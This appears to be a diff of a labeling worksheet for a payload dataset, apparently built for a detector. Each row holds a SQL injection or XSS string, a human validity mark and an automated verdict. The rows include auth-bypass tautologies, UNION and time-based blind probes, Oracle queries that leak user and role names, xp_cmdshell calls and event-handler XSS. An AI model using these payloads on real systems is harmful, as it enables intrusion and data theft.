@@ -1,202 +1,202 @@
 # Spot-validation worksheet. seed=20261129, n=200. Put 1 (well-formed, exploitable-shaped) or 0 in the `valid` column. `suggested` is the automated structural verdict -- a hint to confirm or override, NOT the human answer.
 valid	suggested	id	attack_type	payload
-1	1	sqli-00024	sqli	") or ("x")=("x
-1	1	sqli-00436	sqli	AND EXP(~(SELECT * FROM (SELECT CONCAT('[DELIMITER_START]',(SELECT (ELT([RANDNUM]=[RANDNUM],1))),'[DELIMITER_STOP]','x'))x))
-1	1	sqli-00689	sqli	root') or ('1'='1'/*
-1	1	sqli-00303	sqli	,IIF([RANDNUM]=[RANDNUM],1,1/0)
-1	1	sqli-00161	sqli	'%20or%201=1
-1	1	sqli-00047	sqli	%20or%20x=x
-1	1	sqli-00405	sqli	AND [RANDNUM]=('[DELIMITER_START]'||(CASE WHEN ([RANDNUM]=[RANDNUM]) THEN '1' ELSE '0' END)||'[DELIMITER_STOP]')
-1	1	sqli-00314	sqli	; exec xp_regread
-1	1	sqli-00163	sqli	') or ('a'='a
-1	1	sqli-00199	sqli	(CASE WHEN ([RANDNUM]=[RANDNUM]) THEN (SELECT BENCHMARK([SLEEPTIME]000000,MD5('[RANDSTR]'))) ELSE [RANDNUM])
-1	1	sqli-00641	sqli	or pg_sleep(__TIME__)--
-1	1	sqli-00028	sqli	") or true--
-1	1	sqli-00081	sqli	' AND 1=utl_inaddr.get_host_address((SELECT DISTINCT(USERNAME) FROM (SELECT DISTINCT(USERNAME), ROWNUM AS LIMIT FROM SYS.ALL_USERS) WHERE LIMIT=4)) AND 'i'='i
-1	1	sqli-00495	sqli	OR CASE WHEN [RANDNUM]=[RANDNUM] THEN [RANDNUM] ELSE JSON('[RANDSTR]') END
-1	1	sqli-00149	sqli	' or user like '%
-0	0	sqli-00055	sqli	%2A%7C
-0	1	sqli-00245	sqli	(select top 1
-1	1	sqli-00388	sqli	1234 " AND 1=0 UNION ALL SELECT "root", "81dc9bdb52d04dc20036dbd8313ed055
-1	1	sqli-00543	sqli	admin") or ("1"="1
-1	1	sqli-00528	sqli	a' waitfor delay '0:0:10'--
-1	1	sqli-00090	sqli	' AND 1=utl_inaddr.get_host_address((SELECT DISTINCT(column_name) FROM (SELECT DISTINCT(column_name), ROWNUM AS LIMIT FROM all_tab_columns) WHERE LIMIT=5)) AND 'i'='i
-1	1	sqli-00657	sqli	root" or "1"="1"/*
-1	1	sqli-00714	sqli	x' OR full_name LIKE '%Bob%
-1	1	sqli-00630	sqli	or 1=1#
-1	1	sqli-00005	sqli	" or "" "
-1	1	sqli-00631	sqli	or 1=1/*
-0	0	sqli-00578	sqli	declare @q nvarchar (200) 0x730065006c00650063 ...
-1	1	sqli-00635	sqli	or 3=3
-1	1	sqli-00700	sqli	t'exec master..xp_cmdshell 'nslookup www.google.com'--
-0	0	sqli-00248	sqli	)
-1	1	sqli-00624	sqli	or 1 in (select @@version)--
-1	1	sqli-00452	sqli	IF(SUBSTR(@@version,1,1)<5,BENCHMARK(2000000,SHA1(0xDE7EC71F1)),SLEEP(1))/*'XOR(IF(SUBSTR(@@version,1,1)<5,BENCHMARK(2000000,SHA1(0xDE7EC71F1)),SLEEP(1)))OR'|"XOR(IF(SUBSTR(@@version,1,1)<5,BENCHMARK(2000000,SHA1(0xDE7EC71F1)),​SLEEP(1)))OR"*/
-1	1	sqli-00007	sqli	" or ""*"
-1	1	sqli-00244	sqli	(UPDATEXML([RANDNUM],CONCAT('.','[DELIMITER_START]',(SELECT (ELT([RANDNUM]=[RANDNUM],1))),'[DELIMITER_STOP]'),[RANDNUM1]))
-1	1	sqli-00504	sqli	OR MAKE_SET([RANDNUM]=[RANDNUM],[RANDNUM1])
-1	1	sqli-00401	sqli	AND (SELECT [RANDNUM] FROM (SELECT(SLEEP([SLEEPTIME])))[RANDSTR])
-0	1	sqli-00059	sqli	&apos;%20OR
-1	1	sqli-00715	sqli	x' or 1=1 or 'x'='y
-1	1	sqli-00579	sqli	declare @q nvarchar (200) 0x730065006c00650063007400200040004000760065007200730069006f006e00 exec(@q)
-1	1	sqli-00448	sqli	ELT([RANDNUM]=[RANDNUM],SLEEP([SLEEPTIME]))
-1	1	sqli-00514	sqli	RLIKE (SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN [ORIGVALUE] ELSE 0x28 END))
-1	1	sqli-00001	sqli	 or 1=1 --
-1	1	sqli-00681	sqli	root' or 1=1/*
-1	1	sqli-00669	sqli	root") or ("1"="1"#
-1	1	sqli-00563	sqli	admin') or '1'='1'--
-0	0	sqli-00299	sqli	,@variable
-1	1	sqli-00584	sqli	declare @s varchar (200) select @s = 0x73656c65637420404076657273696f6e exec(@s)
-1	1	sqli-00018	sqli	" or isNULL(1/0) /*
-1	1	sqli-00617	sqli	or 'unusual' = 'unusual'
-1	1	sqli-00224	sqli	(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN DBMS_PIPE.RECEIVE_MESSAGE('[RANDSTR]',[SLEEPTIME]) ELSE [RANDNUM] END) FROM DUAL)
-1	1	sqli-00600	sqli	hi or a=a
-0	0	sqli-00043	sqli	%20'sleep%2050'
-1	0	sqli-00356	sqli	||UTL_HTTP.REQUEST
-1	1	sqli-00486	sqli	OR [RANDNUM]=CONCAT('[DELIMITER_START]',(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN '1' ELSE '0' END)),'[DELIMITER_STOP]')
-1	1	sqli-00445	sqli	BEGIN IF ([RANDNUM]=[RANDNUM]) THEN DBMS_LOCK.SLEEP([SLEEPTIME]); ELSE DBMS_LOCK.SLEEP(0); END IF; END;
-1	1	sqli-00226	sqli	(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN REGEXP_SUBSTRING(REPEAT(RIGHT(CHAR([RANDNUM]),0),[SLEEPTIME]00000000),NULL) ELSE '[RANDSTR]' END) FROM INFORMATION_SCHEMA.SYSTEM_USERS)
-1	1	sqli-00614	sqli	or 'something' = 'some'+'thing'
-1	1	sqli-00613	sqli	or 'a'='a
-1	1	sqli-00039	sqli	"a"" or 1=1--"
-1	1	sqli-00025	sqli	") or benchmark(10000000,MD5(1))#
-1	1	sqli-00518	sqli	SELECT '[DELIMITER_START]'||(CASE WHEN ([RANDNUM]=[RANDNUM]) THEN 1 ELSE 0 END)||'[DELIMITER_STOP]'
-1	1	sqli-00707	sqli	union select * from users where login = char ...
-1	1	sqli-00442	sqli	AND ROW([RANDNUM],[RANDNUM1])>(SELECT COUNT(*),CONCAT('[DELIMITER_START]',(SELECT (ELT([RANDNUM]=[RANDNUM],1))),'[DELIMITER_STOP]',FLOOR(RAND(0)*2))x FROM (SELECT [RANDNUM2] UNION SELECT [RANDNUM3] UNION SELECT [RANDNUM4] UNION SELECT [RANDNUM5])a GROUP BY x)
-1	1	sqli-00344	sqli	;waitfor delay '0:0:__TIME__'--
-1	1	sqli-00672	sqli	root"/*
-1	1	sqli-00096	sqli	' AND 1=utl_inaddr.get_host_address((SELECT DISTINCT(granted_role) FROM (SELECT DISTINCT(granted_role), ROWNUM AS LIMIT FROM dba_role_privs WHERE GRANTEE=SYS.LOGINUSER) WHERE LIMIT=3)) AND 'i'='i
-0	0	sqli-00709	sqli	update
-1	1	sqli-00286	sqli	,(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN DBMS_PIPE.RECEIVE_MESSAGE('[RANDSTR]',[SLEEPTIME]) ELSE 1/(SELECT 0 FROM DUAL) END) FROM DUAL)
-1	1	sqli-00288	sqli	,(SELECT * FROM GENERATE_SERIES([RANDNUM],[RANDNUM],CASE WHEN ([RANDNUM]=[RANDNUM]) THEN 1 ELSE 0 END) LIMIT 1)
-1	1	sqli-00284	sqli	,(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN 1 ELSE 1/(SELECT 0) END))
-1	1	sqli-00013	sqli	" or 1=1
-1	1	sqli-00050	sqli	%27%20or%201=1
-1	1	sqli-00279	sqli	,(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN [ORIGVALUE] ELSE [RANDNUM]*(SELECT [RANDNUM] UNION ALL SELECT [RANDNUM1]) END))
-1	1	sqli-00339	sqli	;SELECT DBMS_PIPE.RECEIVE_MESSAGE('[RANDSTR]',[SLEEPTIME]) FROM DUAL
-0	0	sqli-00607	sqli	limit
-1	1	sqli-00139	sqli	' or 1=1--
-1	1	sqli-00221	sqli	(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN [RANDNUM] ELSE 1/(SELECT 0) END))
-1	1	sqli-00020	sqli	" or sleep(__TIME__)#
-1	1	sqli-00567	sqli	admin') or ('1'='1'--
-1	1	sqli-00463	sqli	OR (SELECT [RANDNUM] FROM (SELECT(SLEEP([SLEEPTIME])))[RANDSTR])
-1	1	sqli-00328	sqli	;SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN [RANDNUM] ELSE 1/(SELECT 0) END)
-1	1	sqli-00505	sqli	OR NOT [RANDNUM]=[RANDNUM]
-1	1	sqli-00186	sqli	'OR '' = '	Allows authentication without a valid username.
-1	1	sqli-00435	sqli	AND ERROR(CONCAT('[DELIMITER_START]',(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN '1' ELSE '0' END)),'[DELIMITER_STOP]')) IS NOT NULL
-1	1	sqli-00216	sqli	(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN [ORIGVALUE] ELSE [RANDNUM] END) FROM SYSMASTER:SYSDUAL)
-1	1	sqli-00476	sqli	OR [RANDNUM]=(SELECT COUNT(*) FROM RDB$FIELDS AS T1,RDB$TYPES AS T2,RDB$COLLATIONS AS T3,RDB$FUNCTIONS AS T4)
-1	1	sqli-00230	sqli	(SELECT [RANDNUM] FROM PG_SLEEP([SLEEPTIME]))
-1	1	sqli-00203	sqli	(CASE WHEN [RANDNUM]=[RANDNUM] THEN [ORIGVALUE] ELSE NULL END)
-1	1	sqli-00311	sqli	; exec ('sel' + 'ect us' + 'er')
-1	1	sqli-00126	sqli	' or ''-'
-1	1	sqli-00432	sqli	AND CASE WHEN [RANDNUM]=[RANDNUM] THEN [RANDNUM] ELSE JSON('[RANDSTR]') END
-1	1	sqli-00259	sqli	));waitfor delay '0:0:__TIME__'--
-1	1	sqli-00213	sqli	(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN (SELECT COUNT(*) FROM ALL_USERS T1,ALL_USERS T2,ALL_USERS T3,ALL_USERS T4,ALL_USERS T5) ELSE [RANDNUM] END) FROM DUAL)
-1	1	sqli-00008	sqli	" or ""^"
-1	1	sqli-00183	sqli	'||UTL_HTTP.REQUEST
-0	1	sqli-00361	sqli	--
-1	1	sqli-00629	sqli	or 1=1 or ''='
-0	0	sqli-00247	sqli	(sqlvuln)
-1	1	sqli-00655	sqli	root" or "1"="1
-0	0	sqli-00038	sqli	"-"
-1	1	xss-01418	xss	<u onkeypress="alert(1)" contenteditable>test</u>
-1	1	xss-00939	xss	<rp ondblclick="alert(1)">test</rp>
-1	1	xss-00653	xss	<iframe srcdoc="&LT;iframe&sol;srcdoc=&amp;lt;img&sol;src=&amp;apos;&amp;apos;onerror=javascript:alert(1)&amp;gt;>">
-1	1	xss-01146	xss	<style>:target {transform: rotate(180deg);}</style><table id=x style="transition:transform 2s" ontransitionrun=alert(1)></table>
-1	1	xss-01184	xss	<style>@keyframes x{}</style><bdo style="animation-name:x" onanimationend="alert(1)"></bdo>
-1	1	xss-01233	xss	<style>@keyframes x{}</style><ul style="animation-name:x" onanimationend="alert(1)"></ul>
-1	1	xss-00680	xss	<img src=``&NewLine; onerror=alert(1)&NewLine;
-1	1	xss-00382	xss	<datalist onfocusout=alert(1) tabindex=1 id=x></datalist><input autofocus>
-1	1	xss-00605	xss	<header onbeforecopy="alert(1)" contenteditable>test</header>
-1	1	xss-00052	xss	&lt;IMG SRC=&quot; &amp;#14;  javascript:alert(&apos;XSS&apos;);&quot;&gt;
-1	1	xss-00752	xss	<listing oncopy="alert(1)" contenteditable>test</listing>
-1	1	xss-00998	xss	<script\x0Atype="text/javascript">javascript:alert(1);</script>
-1	1	xss-01062	xss	<style onreadystatechange=alert(1)></style>
-1	1	xss-00817	xss	<nav oncut="alert(1)" contenteditable>test</nav>
-1	1	xss-01026	xss	<small ondblclick="alert(1)">test</small>
-1	1	xss-00651	xss	<iframe src=javascript:alert(1)>
-1	1	xss-00388	xss	<dd onbeforecut="alert(1)" contenteditable>test</dd>
-1	1	xss-01340	xss	<tbody onbeforecut="alert(1)" contenteditable>test</tbody>
-1	1	xss-00696	xss	<input type=radio id=x onfocusin=alert(1)>
-1	1	xss-01254	xss	<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><ins id=x style="position:absolute;" onanimationcancel="alert(1)"></ins>
-1	1	xss-01382	xss	<thead onmouseup="alert(1)">test</thead>
-1	1	xss-00870	xss	<optgroup id=x tabindex=1 onfocus=alert(1)></optgroup>
-1	1	xss-00621	xss	<html onbeforecopy="alert(1)" contenteditable>test</html>
-1	1	xss-01395	xss	<tr draggable="true" ondrag="alert(1)">test</tr>
-1	1	xss-00360	xss	<col onmouseout="alert(1)">test</col>
-1	1	xss-00262	xss	<basefont draggable="true" ondrag="alert(1)">test</basefont>
-1	1	xss-00552	xss	<footer id=x tabindex=1 onfocusin=alert(1)></footer>
-1	1	xss-01402	xss	<track draggable="true" ondrag="alert(1)">test</track>
-1	1	xss-00818	xss	<nav onkeyup="alert(1)" contenteditable>test</nav>
-1	1	xss-00333	xss	<caption onblur=alert(1) tabindex=1 id=x></caption><input autofocus>
-1	1	xss-00879	xss	<option onmouseover="alert(1)">test</option>
-0	1	xss-00980	xss	<script>
-1	1	xss-00796	xss	<meta draggable="true" ondragleave="alert(1)">test</meta>
-1	1	xss-00238	xss	<article onkeypress="alert(1)" contenteditable>test</article>
-1	1	xss-00270	xss	<basefont onmousemove="alert(1)">test</basefont>
-1	1	xss-01489	xss	http://www.google<script .com>alert(document.location)</script
-1	1	xss-01450	xss	<x contenteditable onpaste=alert(1)>paste here!
-1	1	xss-00109	xss	<;BGSOUND SRC=";javascript:alert(';XSS';);";>;
-1	1	xss-01410	xss	<tt onbeforecut="alert(1)" contenteditable>test</tt>
-1	1	xss-00544	xss	<font onbeforepaste="alert(1)" contenteditable>test</font>
-1	1	xss-01322	xss	<svg><ol onload=alert(1)></ol>
-1	1	xss-00799	xss	<meta onbeforepaste="alert(1)" contenteditable>test</meta>
-1	1	xss-00627	xss	<html onmouseup="alert(1)">test</html>
-1	1	xss-01466	xss	`"'><img src=xxx:x \x0Aonerror=javascript:alert(1)>
-1	1	xss-01158	xss	<style>@keyframes slidein {}</style><command style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></command>
-1	1	xss-01315	xss	<svg><fieldset onload=alert(1)></fieldset>
-1	1	xss-01394	xss	<title onmouseleave="alert(1)">test</title>
-1	1	xss-01486	xss	eval(location.hash.slice(1)>#alert(1)
-1	1	xss-00957	xss	<s id=x tabindex=1 onfocus=alert(1)></s>
-1	1	xss-01207	xss	<style>@keyframes x{}</style><meta style="animation-name:x" onanimationstart="alert(1)"></meta>
-1	1	xss-01205	xss	<style>@keyframes x{}</style><marquee style="animation-name:x" onanimationstart="alert(1)"></marquee>
-1	1	xss-00700	xss	<ins id=x tabindex=1 onbeforedeactivate=alert(1)></ins><input autofocus>
-1	1	xss-00528	xss	<figcaption onkeypress="alert(1)" contenteditable>test</figcaption>
-1	1	xss-00583	xss	<frameset onbeforecut="alert(1)" contenteditable>test</frameset>
-1	1	xss-00631	xss	<i draggable="true" ondragstart="alert(1)">test</i>
-1	1	xss-00607	xss	<header onblur=alert(1) tabindex=1 id=x></header><input autofocus>
-1	1	xss-01268	xss	<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><tt id=x style="position:absolute;" onanimationcancel="alert(1)"></tt>
-1	1	xss-00547	xss	<font onfocusout=alert(1) tabindex=1 id=x></font><input autofocus>
-1	1	xss-00918	xss	<pre onmouseup="alert(1)">test</pre>
-1	1	xss-00622	xss	<html onbeforepaste="alert(1)" contenteditable>test</html>
-1	1	xss-01253	xss	<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><img id=x style="position:absolute;" onanimationcancel="alert(1)"></img>
-1	1	xss-00658	xss	<image onkeydown="alert(1)" contenteditable>test</image>
-1	1	xss-00877	xss	<option onbeforepaste="alert(1)" contenteditable>test</option>
-1	1	xss-01475	xss	ABC<div style="x:\xE2\x80\x82expression(javascript:alert(1)">DEF
-1	1	xss-01167	xss	<style>@keyframes slidein {}</style><marquee style="animation-duration:1s;animation-name:slidein;animation-iteration-count:2" onanimationiteration="alert(1)"></marquee>
-1	1	xss-00281	xss	<bgsound oncontextmenu="alert(1)">test</bgsound>
-1	1	xss-00058	xss	&lt;IMG SRC=JaVaScRiPt:alert(&apos;XSS&apos;)&gt;
-1	1	xss-00086	xss	+ADw-html+AD4APA-body+AD4APA-div+AD4-top secret+ADw-/div+AD4APA-/body+AD4APA-/html+AD4-.toXMLString().match(/.*/m),alert(RegExp.input);
-1	1	xss-00272	xss	<bdi draggable="true" ondragenter="alert(1)">test</bdi>
-1	1	xss-00286	xss	<big oncontextmenu="alert(1)">test</big>
-1	1	xss-00934	xss	<rb onmousedown="alert(1)">test</rb>
-1	1	xss-00698	xss	<input value=<><iframe/src=javascript:confirm(1)
-1	1	xss-00952	xss	<ruby draggable="true" ondragenter="alert(1)">test</ruby>
-1	1	xss-00358	xss	<col onkeypress="alert(1)" contenteditable>test</col>
-1	1	xss-00560	xss	<form draggable="true" ondragleave="alert(1)">test</form>
-1	1	xss-00540	xss	<font draggable="true" ondragleave="alert(1)">test</font>
-1	1	xss-00891	xss	<p style=overflow:auto;font-size:999px onscroll=alert(1)>AAA<x/id=y></p>#y
-1	1	xss-00705	xss	<ins onmousemove="alert(1)">test</ins>
-1	1	xss-00886	xss	<p onclick="alert(1)">test</p>
-1	1	xss-01269	xss	<style>.XSS{background-image:url("javascript:document.vulnerable=true");}</STYLE><A CLASS=XSS></a>
-1	1	xss-01332	xss	<svg><tr onload=alert(1)></tr>
-1	1	xss-00866	xss	<ol onmouseup="alert(1)">test</ol>
-1	1	xss-00841	xss	<noframes draggable="true" ondragend="alert(1)">test</noframes>
-1	1	xss-00917	xss	<pre onfocusout=alert(1) tabindex=1 id=x></pre><input autofocus>
-1	1	xss-01244	xss	<style>@keyframes x{from {left:0;}to {left: 1000px;}}:target {animation:10s ease-in-out 0s 1 x;}</style><command id=x style="position:absolute;" onanimationcancel="alert(1)"></command>
-1	1	xss-00831	xss	<nobr onmousemove="alert(1)">test</nobr>
-1	1	xss-00376	xss	<data oncopy="alert(1)" contenteditable>test</data>
-1	1	xss-00013	xss	"`'><script>\x3Bjavascript:alert(1)</script>
-1	1	xss-01231	xss	<style>@keyframes x{}</style><th style="animation-name:x" onanimationend="alert(1)"></th>
-1	1	xss-00335	xss	<caption onkeydown="alert(1)" contenteditable>test</caption>
-1	1	xss-00496	xss	<dt oncut="alert(1)" contenteditable>test</dt>
-1	1	xss-00578	xss	<frame onkeypress="alert(1)" contenteditable>test</frame>
-1	1	xss-00008	xss	"><img src=x onerror=javascript:alert('A')>
-1	1	xss-00912	xss	<pre draggable="true" ondragleave="alert(1)">test</pre>
-1	1	xss-00456	xss	<div draggable="true" contenteditable>drag me</div><nobr ondrop=alert(1) contenteditable>drop here</nobr>
-1	1	xss-00006	xss	"><BODY onload!#$%&()*~+-_.,:;?@[/|\]^`=alert("XSS")>
-1	1	xss-00992	xss	<script>var request = new XMLHttpRequest();request.open('GET', 'http://html5sec.org/xssme2', false);request.send(null);if (request.status == 200){alert(request.responseText.substr(150,41));}</script>
-1	1	xss-01016	xss	<shadow onmouseleave="alert(1)">test</shadow>
-1	1	xss-01493	xss	javascript://</title></textarea></style></script --><li '//" '*/alert()/*', onclick=alert()//
-1	1	xss-01335	xss	<table oncontextmenu="alert(1)">test</table>
+1	1	sqli-00048	sqli	")%20waitfor%20delay%20'0:0:20'%20/*
+1	1	sqli-00871	sqli	OR EXTRACTVALUE([RANDNUM],CONCAT('\','[DELIMITER_START]',(SELECT (ELT([RANDNUM]=[RANDNUM],1))),'[DELIMITER_STOP]'))
+1	1	sqli-01377	sqli	group by userid having 1=1--
+1	1	sqli-00606	sqli	;(SELECT * FROM (SELECT(SLEEP([SLEEPTIME])))[RANDSTR])
+1	1	sqli-00322	sqli	')) waitfor delay '0:0:20' --
+1	1	sqli-00093	sqli	"),NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL)%20waitfor%20delay%20'0:0:20'%20/*
+1	1	sqli-00809	sqli	ELT([RANDNUM]=[RANDNUM],[ORIGVALUE])
+1	1	sqli-00628	sqli	;SELECT DBMS_PIPE.RECEIVE_MESSAGE('[RANDSTR]',[SLEEPTIME]) FROM DUAL
+1	1	sqli-01474	sqli	root') or ('1'='1'/*
+1	1	sqli-00326	sqli	'))) waitfor delay '0:0:20' --
+1	1	sqli-00398	sqli	';waitfor delay '0:0:5'--
+1	1	sqli-01282	sqli	UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22
+1	1	sqli-00055	sqli	")) or pg_sleep(5)--
+0	0	sqli-00161	sqli	%2A%28%7C%28objectclass%3D%2A%29%29
+1	1	sqli-00989	sqli	ORDER BY 19--
+1	1	sqli-00298	sqli	') or ('1'='1--
+1	1	sqli-00109	sqli	"+if(benchmark(3000000,MD5(1)),NULL,NULL),NULL,NULL,NULL,NULL)%20%23
+1	1	sqli-00490	sqli	))) and 0=benchmark(3000000,MD5(1))%20--
+1	1	sqli-00775	sqli	AND 5650=CONVERT(INT,(UNION ALL SELECTCHAR(88)+CHAR(88)+CHAR(88)))--
+1	1	sqli-01086	sqli	UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14#
+1	1	sqli-01056	sqli	SLEEP(1) /*' or SLEEP(1) or '" or SLEEP(1) or "*/
+1	1	sqli-00180	sqli	' AND 1=utl_inaddr.get_host_address((SELECT COUNT(DISTINCT(USERNAME)) FROM SYS.ALL_USERS)) AND 'i'='i
+1	1	sqli-01314	sqli	admin" or 1=1
+1	1	sqli-01259	sqli	UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9
+1	1	sqli-00010	sqli	" or ""="
+1	1	sqli-01261	sqli	UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9,10
+1	1	sqli-01155	sqli	UNION ALL SELECT @@VERSION,USER(),SLEEP(5),BENCHMARK(1000000,MD5('A')),NULL,NULL,NULL,NULL,NULL,NULL,NULL--
+1	1	sqli-01270	sqli	UNION SELECT @@VERSION,SLEEP(5),USER(),BENCHMARK(1000000,MD5('A')),5,6,7,8,9,10,11,12,13,14#
+1	1	sqli-00495	sqli	)))) waitfor delay '0:0:20' /*
+1	1	sqli-01247	sqli	UNION ALL SELECT USER()--
+1	1	sqli-00903	sqli	ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10
+1	1	sqli-00013	sqli	" or "1"="1
+1	1	sqli-00488	sqli	))) and 0=benchmark(3000000,MD5(1))%20%23
+0	0	sqli-01008	sqli	ORDER BY 26
+1	1	sqli-01443	sqli	root" #
+1	1	sqli-00802	sqli	AS INJECTX WHERE 1=1 AND 1=0#
+1	1	sqli-00117	sqli	"+if(benchmark(3000000,MD5(1)),NULL,NULL),NULL,NULL,NULL,NULL,NULL,NULL,NULL)%20--
+1	1	sqli-00047	sqli	") waitfor delay '0:0:20' /*
+1	1	sqli-01157	sqli	UNION ALL SELECT @@VERSION,USER(),SLEEP(5),BENCHMARK(1000000,MD5('A')),NULL,NULL,NULL--
+1	1	sqli-00895	sqli	ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5#
+0	0	sqli-01028	sqli	ORDER BY 5
+0	0	sqli-00002	sqli	" "
+1	1	sqli-01007	sqli	ORDER BY 25--
+1	1	sqli-01337	sqli	admin' or 1=1--
+1	1	sqli-01126	sqli	UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5,6,7,8,9,10,11,12,13,14,15,16--
+1	1	sqli-00597	sqli	/**/or/**/1/**/=/**/1
+1	1	sqli-01167	sqli	UNION ALL SELECT 1,2,3,4#
+1	1	sqli-00035	sqli	") and 0=benchmark(3000000,MD5(1))%20/*
+1	1	sqli-01233	sqli	UNION ALL SELECT 1,2,3,4,5,6,7,8--
+1	1	sqli-00447	sqli	(SELECT * FROM GENERATE_SERIES([RANDNUM],[RANDNUM],CASE WHEN ([RANDNUM]=[RANDNUM]) THEN 1 ELSE 0 END) LIMIT 1)
+1	1	sqli-01199	sqli	UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22#
+1	1	sqli-00086	sqli	"),NULL,NULL,NULL,NULL)%20waitfor%20delay%20'0:0:20'%20--
+1	1	sqli-00712	sqli	AND [RANDNUM]=(SELECT COUNT(*) FROM SYSMASTER:SYSPAGHDR)
+1	1	sqli-00972	sqli	ORDER BY 13--
+1	1	sqli-00889	sqli	ORDER BY 1,SLEEP(5),3#
+1	1	sqli-00451	sqli	(SELECT 2*(IF((SELECT * FROM (SELECT CONCAT('[DELIMITER_START]',(SELECT (ELT([RANDNUM]=[RANDNUM],1))),'[DELIMITER_STOP]','x'))s), 8446744073709551610, 8446744073709551610)))
+1	1	sqli-01227	sqli	UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15--
+1	1	sqli-01226	sqli	UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16--
+1	1	sqli-00077	sqli	"),(select%20if(count(*)!=-1,benchmark(3000000,MD5(1)),benchmark(3000000,MD5(1))))/*
+1	1	sqli-00049	sqli	")%20waitfor%20delay%20'0:0:20'%20--
+0	0	sqli-01035	sqli	ORDER BY 8
+1	1	sqli-00884	sqli	OR x=y--
+0	0	sqli-00687	sqli	26 %
+1	1	sqli-01168	sqli	UNION ALL SELECT 1,2,3,4,5
+1	1	sqli-01350	sqli	and 0=benchmark(3000000,MD5(1))%20/*
+1	1	sqli-00192	sqli	' AND 1=utl_inaddr.get_host_address((SELECT DISTINCT(USERNAME) FROM (SELECT DISTINCT(USERNAME), ROWNUM AS LIMIT FROM SYS.ALL_USERS) WHERE LIMIT=5)) AND 'i'='i
+1	1	sqli-00810	sqli	EXP(~(SELECT * FROM (SELECT CONCAT('[DELIMITER_START]',(SELECT (ELT([RANDNUM]=[RANDNUM],1))),'[DELIMITER_STOP]','x'))x))
+1	1	sqli-01498	sqli	x' AND members.email IS NULL; --
+1	1	sqli-00572	sqli	,(SELECT CASE WHEN [RANDNUM]=[RANDNUM] THEN [ORIGVALUE] ELSE RAISE_ERROR(70001, '[RANDSTR]') END FROM SYSIBM.SYSDUMMY1)
+1	1	sqli-00575	sqli	,(select%20if(count(*)!=-1,benchmark(3000000,MD5(1)),benchmark(3000000,MD5(1))))/*
+1	1	sqli-00567	sqli	,(SELECT [RANDNUM] FROM (SELECT JSON_KEYS((SELECT CONVERT((SELECT CONCAT('[DELIMITER_START]',(SELECT (ELT([RANDNUM]=[RANDNUM],1))),'[DELIMITER_STOP]')) USING utf8))))x)
+1	1	sqli-01491	sqli	waitfor delay '0:0:20' /*
+1	1	sqli-00025	sqli	" or 1=1--
+0	0	sqli-01378	sqli	handler
+1	1	sqli-00100	sqli	"+if(benchmark(3000000,MD5(1)),NULL,NULL),NULL)%20%23
+1	1	sqli-00558	sqli	,(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN [ORIGVALUE] ELSE 1/(SELECT 0) END))
+0	0	sqli-01482	sqli	sqlvuln
+1	1	sqli-00678	sqli	1)||pg_sleep(5)--
+1	1	sqli-01213	sqli	UNION ALL SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26,27,28,29,30
+1	1	sqli-00277	sqli	' or userid like '%
+1	1	sqli-00442	sqli	(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN REGEXP_SUBSTRING(REPEAT(LEFT(CRYPT_KEY('AES',NULL),0),[SLEEPTIME]00000000),NULL) ELSE '[RANDSTR]' END) FROM (VALUES(0)))
+1	1	sqli-00039	sqli	") or ("1"="1"#
+1	1	sqli-01134	sqli	UNION ALL SELECT 'INJ'||'ECT'||'XXX',2,3,4,5--
+1	1	sqli-00926	sqli	ORDER BY 1,SLEEP(5),BENCHMARK(1000000,MD5('A')),4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23#
+0	0	sqli-01389	sqli	or
+0	0	sqli-01366	sqli	declare @q nvarchar (4000) select @q =
+0	0	sqli-00655	sqli	0x77616974666F722064656C61792027303A303A313027 ...
+1	1	sqli-01009	sqli	ORDER BY 26--
+1	1	sqli-00372	sqli	'+if(benchmark(3000000,MD5(1)),NULL,NULL),NULL,NULL,NULL,NULL,NULL,NULL,NULL,NULL)%20/*
+1	1	sqli-00870	sqli	OR ERROR(CONCAT('[DELIMITER_START]',(SELECT (CASE WHEN ([RANDNUM]=[RANDNUM]) THEN '1' ELSE '0' END)),'[DELIMITER_STOP]')) IS NOT NULL
